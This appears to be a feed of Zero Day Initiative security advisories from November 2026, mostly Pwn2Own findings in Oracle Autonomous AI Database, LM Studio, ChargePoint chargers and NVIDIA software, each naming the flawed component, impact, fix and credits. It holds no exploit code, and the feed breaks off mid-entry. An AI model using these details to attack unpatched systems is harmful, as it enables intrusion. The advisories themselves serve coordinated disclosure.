+
+Taisic Yun (@taisic_) of Xint (@xint_official)
+
+### [ZDI-26-1125: (Pwn2Own) Oracle Autonomous AI Database APEX Improper Input Validation Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1125/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to bypass security checks on affected installations of Oracle Autonomous AI Database
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to bypass security checks on affected installations of Oracle Autonomous AI Database. Authentication is not required to exploit this vulnerability.
+
+The specific flaw exists within the gen_popup_list endpoint. The issue results from improper input validation. An attacker can leverage this in conjunction with other vulnerabilities to execute arbitrary code in the context of the oracle service account.
+
+Additional Details
+
+Oracle has issued an update to correct this vulnerability. More details can be found at: https://www.oracle.com/security-alerts/cspunov2026.html
+
+Disclosure Timeline
+
+2026-10-26 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+### [ZDI-26-1124: (Pwn2Own) Oracle Autonomous AI Database APEX wwv_flow.show Missing Authorization Privilege Escalation Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1124/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to escalate privileges on affected installations of Oracle Autonomous AI Database
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to escalate privileges on affected installations of Oracle Autonomous AI Database. Although authentication is required to exploit this vulnerability, the existing authentication mechanism can be bypassed.
+
+The specific flaw exists within the wwv_flow.show endpoint. The issue results from the lack of authorization prior to allowing access to functionality. An attacker can leverage this vulnerability to escalate privileges to resources normally protected from the user.
+
+Additional Details
+
+Oracle has issued an update to correct this vulnerability. More details can be found at: https://www.oracle.com/security-alerts/cspunov2026.html
+
+Disclosure Timeline
+
+2026-10-26 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+### [ZDI-26-1123: (Pwn2Own) Oracle Autonomous AI Database PL/SQL Gateway Authentication Bypass Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1123/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to bypass authentication on affected installations of Oracle Autonomous AI Database
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to bypass authentication on affected installations of Oracle Autonomous AI Database. Authentication is not required to exploit this vulnerability. The specific flaw exists within the ORDS PL/SQL gateway. The issue results from the lack of authentication prior to allowing access to functionality. An attacker can leverage this vulnerability to bypass authentication on the system.
+
+Additional Details
+
+Oracle has issued an update to correct this vulnerability. More details can be found at: https://www.oracle.com/security-alerts/cspunov2026.html
+
+Disclosure Timeline
+
+2026-10-26 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+### [ZDI-26-1122: (Pwn2Own) Oracle Autonomous AI Database ORDS APEX SSO Exchange Token Authentication Bypass Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1122/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to bypass authentication on affected installations of Oracle Autonomous AI Database
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to bypass authentication on affected installations of Oracle Autonomous AI Database. Authentication is not required to exploit this vulnerability. The specific flaw exists within the ORDS APEX SSO exchange token mechanism. The issue results from the lack of authorization prior to allowing access to functionality. An attacker can leverage this vulnerability to bypass authentication and execute arbitrary code in the context of the ADMIN database user.
+
+Additional Details
+
+Oracle has issued an update to correct this vulnerability. More details can be found at: https://www.oracle.com/security-alerts/cspunov2026.html
+
+Disclosure Timeline
+
+2026-10-26 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+2026-11-24 - Advisory Updated
+
+Credit
+
+Connor Laidlaw and Matthew Keeley of PlatformSecurity
+
+### [ZDI-26-1121: (Pwn2Own) LM Studio MCP Tool Schema Code Injection Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1121/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of LM Studio
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of LM Studio. Authentication is not required to exploit this vulnerability.
+
+The specific flaw exists within the processing of MCP tool schemas. The issue results from the lack of proper validation of a user-supplied schema before using it to generate code. An attacker can leverage this vulnerability to execute code in the context of the service account.
+
+Additional Details
+
+Fixed in LM Studio 0.4.16 https://lmstudio.ai/changelog/lmstudio/lmstudio-v0.4.16
+
+Disclosure Timeline
+
+2026-06-02 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+2026-11-24 - Advisory Updated
+
+Credit
+
+Nikolaos Mourousias (@deltaclock), Caue Obici (@caueobici) and Bruno Halltari (@BrunoModificato) of OtterSec
+
+### [ZDI-26-1120: (Pwn2Own) LM Studio Plugin Sandbox Directory Traversal Arbitrary File Creation Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1120/)
+2026-11-24 · ZDI Published Advisories · Bitdefender
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to create arbitrary files on affected installations of LM Studio
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to create arbitrary files on affected installations of LM Studio. Authentication is required to exploit this vulnerability.
+
+The specific flaw exists within the plugin sandbox. The issue results from the lack of proper validation of a user-supplied path prior to using it in file operations. An attacker can leverage this vulnerability to execute arbitrary code in the context of the service account.
+
+Additional Details
+
+Fixed in LM Studio 0.4.16 https://lmstudio.ai/changelog/lmstudio/lmstudio-v0.4.16
+
+Disclosure Timeline
+
+2026-06-02 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+2026-11-24 - Advisory Updated
+
+Credit
+
+Billy (@st424204), Pan Zhenpeng(@Peterpan980927), Weiming Shi (@bestswngs) of STARLabs SG (@starlabs_sg)
+
+### [ZDI-26-1119: (Pwn2Own) LM Studio Weak Credentials Authentication Bypass Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1119/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to bypass authentication on affected installations of LM Studio
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to bypass authentication on affected installations of LM Studio. Authentication is not required to exploit this vulnerability.
+
+The specific flaw exists within the authentication mechanism for the CLI identity. The issue results from the use of weak credentials. An attacker can leverage this in conjunction with other vulnerabilities to bypass authentication on the system.
+
+Additional Details
+
+Fixed in LM Studio 0.4.16 https://lmstudio.ai/changelog/lmstudio/lmstudio-v0.4.16
+
+Disclosure Timeline
+
+2026-06-02 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+2026-11-24 - Advisory Updated
+
+Credit
+
+Billy (@st424204), Pan Zhenpeng(@Peterpan980927), Weiming Shi (@bestswngs) of STARLabs SG (@starlabs_sg)
+
+### [ZDI-26-1118: (Pwn2Own) LM Studio JSON Schema Validation Error Message Information Disclosure Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1118/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to disclose sensitive information on affected installations of LM Studio
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to disclose sensitive information on affected installations of LM Studio. Authentication is not required to exploit this vulnerability.
+
+The specific flaw exists within the handling of errors in JSON schema validation. The issue results from the exposure of sensitive information in error messages returned to the client. An attacker can leverage this in conjunction with other vulnerabilities to disclose information in the context of the service account.
+
+Additional Details
+
+Fixed in LM Studio 0.4.16 https://lmstudio.ai/changelog/lmstudio/lmstudio-v0.4.16
+
+Disclosure Timeline
+
+2026-06-02 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+2026-11-24 - Advisory Updated
+
+Credit
+
+Billy (@st424204), Pan Zhenpeng(@Peterpan980927), Weiming Shi (@bestswngs) of STARLabs SG (@starlabs_sg)
+
+### [ZDI-26-1117: (Pwn2Own) LM Studio JSON Schema Server-Side Request Forgery Information Disclosure Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1117/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to disclose sensitive information on affected installations of LM Studio
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to disclose sensitive information on affected installations of LM Studio. Authentication is not required to exploit this vulnerability.
+
+The specific flaw exists within the handling of JSON schema references in chat completion requests. The issue results from the lack of proper validation of a URI prior to accessing resources. An attacker can leverage this in conjunction with other vulnerabilities to disclose information in the context of the service account.
+
+Additional Details
+
+Fixed in LM Studio 0.4.16https://lmstudio.ai/changelog/lmstudio/lmstudio-v0.4.16
+
+Disclosure Timeline
+
+2026-06-02 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+2026-11-24 - Advisory Updated
+
+Credit
+
+Billy (@st424204), Pan Zhenpeng(@Peterpan980927), Weiming Shi (@bestswngs) of STARLabs SG (@starlabs_sg)
+
+### [ZDI-26-1116: (Pwn2Own) Synology DiskStation DS925+ VerifySamlResponse Authentication Bypass Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1116/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows network-adjacent attackers to bypass authentication on affected installations of Synology DiskStation DS925+ devices
+
+Vulnerability Details
+
+This vulnerability allows network-adjacent attackers to bypass authentication on affected installations of Synology DiskStation DS925+ devices. Although authentication is required to exploit this vulnerability, the existing authentication mechanism can be bypassed.
+
+The specific flaw exists within the handling of the Issuer parameter provided to the SYNO::SSO::SSOSAMLClient::VerifySamlResponse endpoint. A crafted authentication header can cause authentication to succeed without providing proper credentials. An attacker can leverage this vulnerability to bypass authentication on the system.
+
+Additional Details
+
+Synology has issued an update to correct this vulnerability. More details can be found at: https://www.synology.com/en-global/security/advisory/Synology_SA_25_14
+
+Disclosure Timeline
+
+2025-11-18 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+2026-11-24 - Advisory Updated
+
+Credit
+
+Le Trong Phuc (chanze@VRC) and Cao Ngoc Quy (Chino Kafuu)
+
+### [ZDI-26-1115: (Pwn2Own) ChargePoint Home Flex Debug Interface With Improper Access Control Authentication Bypass Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1115/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows physically present attackers to bypass authentication on affected ChargePoint Home Flex EV chargers
+
+Vulnerability Details
+
+This vulnerability allows physically present attackers to bypass authentication on affected ChargePoint Home Flex EV chargers. Authentication is not required to exploit this vulnerability.
+
+The specific flaw exists within the serial debug interface. The issue results from the lack of access control prior to allowing access to functionality. An attacker can leverage this vulnerability to bypass authentication on the system.
+
+Additional Details
+
+Fixed in Home Flex firmware version: 2024.02.00.259-alpha
+
+Disclosure Timeline
+
+2026-03-11 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+2026-11-24 - Advisory Updated
+
+Credit
+
+Bongeun Koo (@kiddo_pwn) and Evangelos Daravigkas (@freddo_1337) of Team DDOS
+
+### [ZDI-26-1114: (Pwn2Own) ChargePoint Home Flex busybox Unnecessary Privileges Local Privilege Escalation Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1114/)
+2026-11-24 · ZDI Published Advisories · Bitdefender
+Evidence: first-party · single source · full text
+
+> An attacker must first obtain the ability to execute low-privileged code on the target system in order to exploit this vulnerability
+
+Vulnerability Details
+
+This vulnerability allows local attackers to escalate privileges on affected installations of ChargePoint Home Flex EV chargers. An attacker must first obtain the ability to execute low-privileged code on the target system in order to exploit this vulnerability.
+
+The specific flaw exists within the busybox binary. The issue results from the setuid flag being set. An attacker can leverage this vulnerability to escalate privileges and execute arbitrary code in the context of root.
+
+Additional Details
+
+Fixed in Home Flex firmware version: 2024.02.00.259-alpha
+
+Disclosure Timeline
+
+2026-03-19 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+2026-11-24 - Advisory Updated
+
+Credit
+
+Sina Kheirkhah (@SinSinology) of Summoning Team (@SummoningTeam)
+
+### [ZDI-26-1113: (Pwn2Own) ChargePoint Home Flex wpa_passphrase Command Injection Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1113/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows network-adjacent attackers to execute arbitrary code on affected installations of ChargePoint Home Flex EV chargers
+
+Vulnerability Details
+
+This vulnerability allows network-adjacent attackers to execute arbitrary code on affected installations of ChargePoint Home Flex EV chargers. Authentication is not required to exploit this vulnerability.
+
+The specific flaw exists within the PSK parameter passed to the wpa_passphrase endpoint. The issue results from the lack of proper validation of a user-supplied string before using it to execute a system call. An attacker can leverage this vulnerability to execute arbitrary code in the context of root.
+
+Additional Details
+
+Fixed in Home Flex firmware version: 2024.02.00.259-alpha
+
+Disclosure Timeline
+
+2026-03-11 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+2026-11-24 - Advisory Updated
+
+Credit
+
+Tobias Scharnowski (@ScepticCtf), Felix Buchmann, and Kristian Covic of Fuzzware.io
+
+### [ZDI-26-1112: (Pwn2Own) ChargePoint Home Flex ssh Hard-coded Credentials Authentication Bypass Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1112/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows network-adjacent attackers to bypass authentication on affected installations of ChargePoint Home Flex EV chargers
+
+Vulnerability Details
+
+This vulnerability allows network-adjacent attackers to bypass authentication on affected installations of ChargePoint Home Flex EV chargers. Authentication is not required to exploit this vulnerability.
+
+The specific flaw exists within the ssh service, which listens on TCP port 22 by default. The issue results from the use of hard-coded credentials. An attacker can leverage this vulnerability to bypass authentication on the system.
+
+Additional Details
+
+Fixed in Home Flex firmware version: 2024.02.00.259-alpha
+
+Disclosure Timeline
+
+2026-03-19 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+2026-11-24 - Advisory Updated
+
+Credit
+
+Sina Kheirkhah (@SinSinology) of Summoning Team (@SummoningTeam)
+
+### [ZDI-26-1111: (Pwn2Own) ChargePoint Home Flex uploadsm filetype Link Following Local Privilege Escalation Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1111/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> An attacker must first obtain the ability to execute low-privileged code on the target system in order to exploit this vulnerability
+
+Vulnerability Details
+
+This vulnerability allows local attackers to escalate privileges on affected installations of ChargePoint Home Flex EV chargers. An attacker must first obtain the ability to execute low-privileged code on the target system in order to exploit this vulnerability.
+
+The specific flaw exists within the handling of the filetype parameter passed to the uploadsm endpoint. By creating a symbolic link, an attacker can abuse the service to write an arbitrary file. An attacker can leverage this vulnerability to escalate privileges and execute arbitrary code in the context of root.
+
+Additional Details
+
+Fixed in Home Flex firmware version: 2024.02.00.259-alpha
+
+Disclosure Timeline
+
+2026-03-11 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+2026-11-24 - Advisory Updated
+
+Credit
+
+ZIEN, Inc. HYEONJUN LEE (@gul9ul), YOUNGHUN KWON (@d0kk2bi), HYEOKJONG YUN (@dig06161), DOHWAN KIM (@neko__hat), HANRYEOL PARK (@hanR0724), HYOJIN LEE (@meixploit), JINYEONG YOON, YOUNGMIN CHO (@ZIEN0621)
+
+### [ZDI-26-1110: (Pwn2Own) ChargePoint Home Flex dwnldlogsm tar Command Injection Local Privilege Escalation Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1110/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> An attacker must first obtain the ability to execute low-privileged code on the target system in order to exploit this vulnerability
+
+Vulnerability Details
+
+This vulnerability allows local attackers to escalate privileges on affected installations of ChargePoint Home Flex EV chargers. An attacker must first obtain the ability to execute low-privileged code on the target system in order to exploit this vulnerability.
+
+The specific flaw exists within the tar function. The issue results from the lack of proper validation of a user-supplied string before using it to execute a system call. An attacker can leverage this vulnerability to escalate privileges and execute arbitrary code in the context of root.
+
+Additional Details
+
+Fixed in Home Flex firmware version: 2024.02.00.259-alpha
+
+Disclosure Timeline
+
+2026-03-11 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+2026-11-24 - Advisory Updated
+
+Credit
+
+Bongeun Koo (@kiddo_pwn) and Evangelos Daravigkas (@freddo_1337) of Team DDOS
+
+### [ZDI-26-1109: Microsoft Windows EMF File Parsing NTLM Response Information Disclosure Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1109/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to disclose NTLM responses on affected installations of Microsoft Windows
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to disclose NTLM responses on affected installations of Microsoft Windows. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the parsing of EMF image data. The issue results from incorrect implementation of a protection mechanism. An attacker can leverage this vulnerability to disclose NTLM responses in the context of the current user.
+
+Additional Details
+
+Microsoft has issued an update to correct this vulnerability. More details can be found at: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-121680
+
+Disclosure Timeline
+
+2026-08-04 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+2026-11-24 - Advisory Updated
+
+Credit
+
+Alex Williams from Pellera Technologies
+
+### [ZDI-26-1108: (Pwn2Own) NVIDIA GPU Display Drivers TLS State Deadlock Denial-of-Service Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1108/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> An attacker must first obtain the ability to execute low-privileged code on the target system, even if only within a container, in order to exploit this vulnerability
+
+Vulnerability Details
+
+This vulnerability allows local attackers to create a denial-of-service condition on affected installations of NVIDIA GPU Display Drivers. An attacker must first obtain the ability to execute low-privileged code on the target system, even if only within a container, in order to exploit this vulnerability.
+
+The specific flaw exists within the handling of IRQL_RAISED flags. A crafted IOCTL request can create a deadlock on a worker thread. An attacker can leverage this vulnerability to create a denial-of-service condition on the target host system.
+
+Additional Details
+
+NVIDIA has issued an update to correct this vulnerability. More details can be found at: https://nvidia.custhelp.com/app/answers/detail/a_id/5821
+
+Disclosure Timeline
+
+2026-05-29 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+### [ZDI-26-1107: (Pwn2Own) NVIDIA GPU Display Drivers FINN Serializer Untrusted Pointer Dereference Information Disclosure Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1107/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> An attacker must first obtain the ability to execute low-privileged code on the target system, even if only within a container, in order to exploit this vulnerability
+
+Vulnerability Details
+
+This vulnerability allows local attackers to disclose sensitive information on affected installations of NVIDIA GPU Display Drivers. An attacker must first obtain the ability to execute low-privileged code on the target system, even if only within a container, in order to exploit this vulnerability.
+
+The specific flaw exists within the NVIDIA Resource Manager. The issue results from the lack of proper validation of a user-supplied value prior to dereferencing it as a pointer. An attacker can leverage this in conjunction with other vulnerabilities to escalate privileges and execute arbitrary code in the context of the kernel on the target host system.
+
+Additional Details
+
+NVIDIA has issued an update to correct this vulnerability. More details can be found at: https://nvidia.custhelp.com/app/answers/detail/a_id/5861/~/security-bulletin%3A-nvidia-gpu-display-driver---september-2026
+
+Disclosure Timeline
+
+2026-05-29 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+### [ZDI-26-1106: (Pwn2Own) NVIDIA Megatron Bridge _validate_target_prefix Permissive List of Allowed Inputs Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1106/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of NVIDIA Megatron Bridge
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of NVIDIA Megatron Bridge. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the handling of model metadata. A crafted target value can trigger the instantiation of unexpected objects. An attacker can leverage this vulnerability to execute code in the context of the application container.
+
+Additional Details
+
+NVIDIA has issued an update to correct this vulnerability. More details can be found at: https://nvidia.custhelp.com/app/answers/detail/a_id/5868
+
+Disclosure Timeline
+
+2026-06-03 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+2026-11-24 - Advisory Updated
+
+Credit
+
+Satoki Tsuji (@satoki00) / Ikotas Labs, Inc.
+
+### [ZDI-26-1105: (Pwn2Own) NVIDIA Megatron Bridge ModelConfig Unsafe Reflection Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1105/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of NVIDIA Megatron Bridge
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of NVIDIA Megatron Bridge. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the handling of model metadata. The process does not properly restrict a user-supplied argument before using it to import a module. An attacker can leverage this vulnerability to execute code within the application container.
+
+Additional Details
+
+NVIDIA has issued an update to correct this vulnerability. More details can be found at: https://nvidia.custhelp.com/app/answers/detail/a_id/5868
+
+Disclosure Timeline
+
+2026-06-03 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+### [ZDI-26-1104: (Pwn2Own) NVIDIA Megatron Bridge Weight Map Directory Traversal Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1104/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of NVIDIA Megatron Bridge
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of NVIDIA Megatron Bridge. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the handling of weight maps. The issue results from the lack of proper validation of a user-supplied path prior to using it in file operations. An attacker can leverage this vulnerability to execute code within the application container.
+
+Additional Details
+
+NVIDIA has issued an update to correct this vulnerability. More details can be found at: https://nvidia.custhelp.com/app/answers/detail/a_id/5868
+
+Disclosure Timeline
+
+2026-06-03 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+2026-11-24 - Advisory Updated
+
+Credit
+
+haehae (@haehaeYang) of Out of Bounds
+
+### [ZDI-26-1103: (Pwn2Own) NVIDIA GPU Display Drivers Video Encoder Improper Update of Reference Count Local Privilege Escalation Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1103/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> An attacker must first obtain the ability to execute low-privileged code on the target system, even if only within a container, in order to exploit this vulnerability
+
+Vulnerability Details
+
+This vulnerability allows local attackers to escalate privileges on affected installations of NVIDIA GPU Display Drivers. An attacker must first obtain the ability to execute low-privileged code on the target system, even if only within a container, in order to exploit this vulnerability.
+
+The specific flaw exists within the handling of memory buffers in encode pipelines. A crafted IOCTL request can force the NVIDIA GPU driver to incorrectly update a reference count. An attacker can leverage this vulnerability to escalate privileges and execute arbitrary code in the context of the kernel on the target host system.
+
+Additional Details
+
+NVIDIA has issued an update to correct this vulnerability. More details can be found at: https://nvidia.custhelp.com/app/answers/detail/a_id/5861
+
+Disclosure Timeline
+
+2026-06-03 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+2026-11-24 - Advisory Updated
+
+Credit
+
+chompie of IBM X-Force Offensive Research (XOR)
+
+### [ZDI-26-1102: (Pwn2Own) NVIDIA GPU Display Drivers Resource Manager Use-After-Free Local Privilege Escalation Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1102/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> An attacker must first obtain the ability to execute low-privileged code on the target system, even if only within a container, in order to exploit this vulnerability
+
+Vulnerability Details
+
+This vulnerability allows local attackers to escalate privileges on affected installations of NVIDIA GPU Display Drivers. An attacker must first obtain the ability to execute low-privileged code on the target system, even if only within a container, in order to exploit this vulnerability.
+
+The specific flaw exists within the processing of self-referential maps. The issue results from the lack of validating the existence of an object prior to performing operations on the object. An attacker can leverage this vulnerability to escalate privileges and execute arbitrary code in the context of the kernel on the target host system.
+
+Additional Details
+
+NVIDIA has issued an update to correct this vulnerability. More details can be found at: https://nvidia.custhelp.com/app/answers/detail/a_id/5861
+
+Disclosure Timeline
+
+2026-06-03 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+### [ZDI-26-1101: NVIDIA GPU Display Drivers NVOS32_FUNCTION_ALLOC_OS_DESCRIPTOR Incorrect Permission Assignment Local Privilege Escalation Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1101/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> An attacker must first obtain the ability to execute low-privileged code on the target system, even if only within a container, in order to exploit this vulnerability
+
+Vulnerability Details
+
+This vulnerability allows local attackers to escalate privileges on affected installations of NVIDIA GPU Display Drivers. An attacker must first obtain the ability to execute low-privileged code on the target system, even if only within a container, in order to exploit this vulnerability.
+
+The specific flaw exists within the handling of NVOS32_FUNCTION_ALLOC_OS_DESCRIPTOR requests. The issue results from incorrect permissions on a resource used by the driver. An attacker can leverage this vulnerability to escalate privileges and execute arbitrary code in the context of root on the target host system.
+
+Additional Details
+
+NVIDIA has issued an update to correct this vulnerability. More details can be found at: https://nvidia.custhelp.com/app/answers/detail/a_id/5861
+
+Disclosure Timeline
+
+2026-08-05 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+2026-11-24 - Advisory Updated
+
+Credit
+
+Brandon Evans (@0x1nsomnia), Michael DePlante (@izobashi), and John Simpson (@Thracky) of TrendAI Zero Day Initiative
+
+### [ZDI-26-1100: NVIDIA Megatron Dataset Cache Deserialization of Untrusted Data Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1100/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of NVIDIA Megatron
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of NVIDIA Megatron. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the dataset cache loading functionality. The issue results from the lack of proper validation of user-supplied data, which can result in deserialization of untrusted data. An attacker can leverage this vulnerability to execute code in the context of the current user.
+
+Additional Details
+
+NVIDIA has issued an update to correct this vulnerability. More details can be found at: https://github.com/NVIDIA/product-security/blob/main/2026/5926/5926.md
+
+Disclosure Timeline
+
+2026-06-18 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+2026-11-24 - Advisory Updated
+
+Credit
+
+LemonTea1014 (@LteaaR1014) from ICEDTEA CTF
+
+### [ZDI-26-1099: NVIDIA AIStore Object Rename Directory Traversal Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1099/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of NVIDIA AIStore
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of NVIDIA AIStore. Authentication is not required to exploit this vulnerability.
+
+The specific flaw exists within the rename object handler. The issue results from the lack of proper validation of a user-supplied path prior to using it in file operations. An attacker can leverage this vulnerability to execute code in the context of root.
+
+Additional Details
+
+NVIDIA has issued an update to correct this vulnerability. More details can be found at: https://github.com/NVIDIA/product-security/blob/main/2026/5889/5889.md
+
+Disclosure Timeline
+
+2026-07-24 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+2026-11-24 - Advisory Updated
+
+Credit
+
+Mat Powell of TrendAI Zero Day Initiative
+
+### [ZDI-26-1098: NVIDIA AIStore dsort Server-Side Request Forgery Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1098/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to initiate arbitrary server-side requests on affected installations of NVIDIA AIStore
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to initiate arbitrary server-side requests on affected installations of NVIDIA AIStore. Authentication is not required to exploit this vulnerability.
+
+The specific flaw exists within the distributed sort handler. The issue results from the lack of proper validation of a URI prior to accessing resources. An attacker can leverage this vulnerability to initiate requests in the context of the service account.
+
+Additional Details
+
+NVIDIA has issued an update to correct this vulnerability. More details can be found at: https://github.com/NVIDIA/product-security/blob/main/2026/5889/5889.md
+
+Disclosure Timeline
+
+2026-07-10 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+### [ZDI-26-1097: NVIDIA AIStore ht Server-Side Request Forgery Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1097/)
